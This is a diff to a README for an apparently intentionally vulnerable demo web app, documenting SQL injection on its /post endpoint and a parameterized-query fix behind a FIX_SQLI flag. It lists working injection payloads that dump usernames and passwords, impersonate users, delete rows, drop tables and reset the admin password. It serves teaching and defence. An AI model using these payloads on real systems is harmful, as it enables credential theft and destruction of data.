@@ -29,30 +29,41 @@ The username and password are stored in a plaintext cookie, which makes MitM att
 The post creation process is subject to SQL injection.
 
 ## SQL Injection Demonstration and Prevention  
+`CWE-89: Improper Neutralization of Special Elements used in an SQL Command`
+
 The `/post` endpoint is vulnerable to SQL injection when `FIX_SQLI` is set to `FALSE` (default).
 
-#### Demonstration
-Submit any of the below strings on `/post` while authenticated.
+#### Test Payloads (Submit via `/post` while logged in)
 1. **Exfiltrate `users` table into the public message board:**
    ```sql
    hello'); INSERT INTO posts (uid, content) SELECT id, username || ':' || password FROM users; --
 
-2. **Delete a specific post by ID:**
+2. **Post a message as someone else:**
+    ```sql
+    This account is hacked'); UPDATE posts SET uid = (SELECT id FROM users WHERE username = 'bob') WHERE id = (SELECT MAX(id) FROM posts); -- 
+
+3. **Delete a specific post by ID:**
     ```sql
     ok'); DELETE FROM posts WHERE id = 1; --
 
-3. **Delete a specific user and their posts:**
+4. **Delete a specific user and their posts:**
     ```sql
     ok'); DELETE FROM posts WHERE uid = (SELECT id FROM users WHERE username = 'bob'); DELETE FROM users WHERE username = 'bob'; --
 
-4. **Drop the posts table:**
+5. **Drop the posts table:**
     ```sql
     bye'); DROP TABLE posts; --
 
-5. **Drop the users table:**
+6. **Drop the users table:**
     ```sql
     bye'); DROP TABLE users CASCADE; --
 
+7. **Second order SQLI attack using username:**
+    ```sql
+    x' UNION SELECT id FROM users WHERE username='admin' --
+    or
+    a'; UPDATE users SET password='hacked' WHERE username='admin'; SELECT 1; --
+    
 ### Mitigation
 Setting `FIX_SQLI` to `TRUE` uses safe versions of the post function that are immune to SQL injection. 
 This is achieved using parameterized queries.
